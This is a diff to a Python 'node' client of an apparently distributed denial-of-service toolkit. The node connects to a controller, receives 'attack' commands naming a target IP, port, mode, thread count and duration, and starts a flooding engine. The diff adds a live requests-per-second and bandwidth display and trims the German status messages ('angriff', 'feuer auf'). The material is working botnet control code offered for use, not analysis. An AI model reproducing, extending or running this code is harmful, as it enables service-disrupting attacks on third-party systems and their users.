@@ -84,7 +84,7 @@ BANNER = r"""
 ⠀⠀⠀⠀⠀⠀⢀⡩⠽⢿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣾⣿⣿⣿⣿⣿⣟⢲⣖⠒⢤⠄⢠⠀⢠⢤⠀⡄⢀⡀⠐⡑⢉⣋⡙⢻⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡿⣿⣧⣤⣖⡤⠤⠒⠀⠀⠀⠀
 ⠀⠀⠀⠀⠀⠀⠀⠭⣵⠾⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣭⡙⠯⠀⠮⠤⠎⡀⠯⠁⠸⠁⠼⠀⠜⢇⣨⣷⣛⣻⣻⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡿⡷⡶⠯⠏⠉⠑⣢⠤⠆⠀⠀
 ⠀⠀⠀⠀⠐⠒⠚⠙⢉⣯⣭⣷⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡾⣵⣲⠯⠁⡆⡠⠃⡴⠀⠀⢠⠞⣆⠴⠒⡰⠀⠚⣭⣛⣻⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣽⣿⠷⠒⠢⠬⣉⠁⠀⠀⠀⠀
-⠀⠀⠀⠀⠀⠴⠶⠾⠾⠿⠿⢿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡿⣽⡿⣽⣽⢾⡿⢧⠭⠤⠤⠭⠤⠤⠭⠩⠈⠉⠁⠓⠂⠉⠻⠟⠻⠛⠿⠿⠿⠿⠿⠿⠿⠿⢿⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣷⣟⣛⠉⠭⠽⠭⢭⣥⠤⡤⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠴⠶⠾⠾⠿⠿⢿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡿⣽⡿⣽⣽⢾⡿⢧⠭⠤⠤⠭⠤⠤⠭⠩⠈⠉⠁⠓⠂⠉⠻⠟⠻⠛⠿⠿⠿⠿⠿⠿⠿⠿⢿⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣷⣟⣛⠉⠭⠽⠭⢭⣥⠤⡤⠀⠀⠀⠀
 ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠉⠀⠀⠀⠀⠉⠉⠋⠉⠉⠉⠀⠀⠀⠀⠀⠀⠀⠈⠉⠛⠛⠛⠛⠉⠀⠈⠉⠉⠉⠉⠉⠉⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
 """
 
@@ -106,6 +106,14 @@ Y           Y           Y    Y
 """
 
 
+def human(n):
+    for u in ("", "k", "M", "G"):
+        if n < 1000:
+            return f"{n:.0f}{u}"
+        n /= 1000.0
+    return f"{n:.0f}T"
+
+
 def glow(text, col=W):
     print(DIM + " " + text + RST)
     print("\033[1A\r" + B + col + text + RST, flush=True)
@@ -119,7 +127,7 @@ def log(tag, msg, col=WD):
     print(f"{GR}{time.strftime('%H:%M:%S')}{RST} {DIM}│{RST} {R}{tag:<10}{RST} {col}{msg}{RST}", flush=True)
 
 
-def screen(title, sub=""):
+def screen(title):
     os.system("clear")
     cols = shutil.get_terminal_size((70, 40)).columns
     if cols >= 110:
@@ -129,7 +137,7 @@ def screen(title, sub=""):
         glow(l)
     print()
     beam()
-    print(f"{R}{B}▌{RST} {W}{B}{title.upper()}{RST}  {GR}{sub}{RST}")
+    print(f"{R}{B}▌{RST} {W}{B}{title.upper()}{RST}")
     beam()
     print()
 
@@ -142,6 +150,10 @@ class Engine:
         self.lock = threading.Lock()
         self.hits = 0
         self.byts = 0
+        self.pps = 0
+        self.bw = 0
+        self.drawn = False
+        self.t0 = time.time()
         self.host = cfg["host"]
         self.ip = cfg["ip"]
         self.port = int(cfg["port"])
@@ -155,6 +167,19 @@ class Engine:
         with self.lock:
             self.hits += h
             self.byts += b
+
+    def _draw(self, el):
+        lines = [
+            f" {R}target{RST}  {W}{self.host}{RST} {DIM}→{RST} {W}{self.ip}:{self.port}{RST} "
+            f"{DIM}·{RST} {W}{self.mode}{RST} {DIM}·{RST} {W}{self.cfg.get('threads')} thr{RST}",
+            f" {R}{el:>4}s{RST} {DIM}│{RST} {W}{human(self.pps)} req/s{RST} "
+            f"{DIM}·{RST} {W}{human(self.bw)}B/s{RST} {DIM}·{RST} {W}{self.hits} hits{RST}",
+        ]
+        if self.drawn:
+            print(f"\033[{len(lines)}A", end="")
+        for l in lines:
+            print("\r\033[K" + l, flush=True)
+        self.drawn = True
 
     def _http(self):
         while not self.stop_ev.is_set():
@@ -207,8 +232,12 @@ class Engine:
             time.sleep(1)
             with self.lock:
                 h, b = self.hits, self.byts
-            self.emit({"t": "stats", "pps": h - lh, "bw": b - lb})
+            self.pps = h - lh
+            self.bw = b - lb
+            self.emit({"t": "stats", "pps": self.pps, "bw": self.bw})
             lh, lb = h, b
+            if not self.stop_ev.is_set():
+                self._draw(int(time.time() - self.t0))
 
     def _watchdog(self):
         time.sleep(int(self.cfg.get("duration", 60)))
@@ -227,20 +256,23 @@ class Engine:
             return
         self.stop_ev.set()
         with self.lock:
-            log("done", f"{self.hits} hits · {self.byts/1048576:.1f} MB", W)
+            h, b = self.hits, self.byts
+        time.sleep(0.15)
+        print()
+        log("done", f"{h} hits · {b/1048576:.1f} MB", W)
 
 
 async def main():
     host = sys.argv[1] if len(sys.argv) > 1 else input("controller ip › ").strip()
     port = int(sys.argv[2]) if len(sys.argv) > 2 else 5555
 
-    screen("node", "verbinde …")
+    screen("node")
     while True:
         try:
             reader, writer = await asyncio.open_connection(host, port)
             break
         except OSError as e:
-            print(f" {RD}{e}{RST}  {GR}retry …{RST}")
+            print(f" {RD}{e}{RST}")
             await asyncio.sleep(2)
 
     loop = asyncio.get_running_loop()
@@ -261,9 +293,10 @@ async def main():
     st = asyncio.create_task(sender())
     engine = None
 
-    screen("node", f"verbunden mit {host}:{port}")
+    screen("node")
+    print(f" {R}ctl{RST}  {W}{host}:{port}{RST}")
     emit({"t": "hello"})
-    log("node", "bereit — warte auf befehl", W)
+    log("node", "bereit", W)
 
     try:
         while True:
@@ -273,13 +306,11 @@ async def main():
                 break
             m = json.loads(raw)
             if m["t"] == "attack":
-                screen("angriff", f"{m['mode']} → {m['ip']}:{m['port']}")
+                screen("angriff")
                 beam()
-                print(f" {R}target{RST}  {W}{m['ip']}:{m['port']}{RST}  {DIM}·{RST} {W}{m['mode']}{RST}")
-                print(f" {R}threads{RST} {W}{m['threads']}{RST}  {DIM}·{RST} {W}{m['duration']}s{RST}")
+                log("node", f"{m['mode']} → {m['ip']}:{m['port']}", W)
                 beam()
                 print()
-                log("node", f"feuer auf {m['ip']}:{m['port']} ({m['mode']})", W)
                 engine = Engine(m, emit)
                 engine.start()
             elif m["t"] == "stop" and engine:
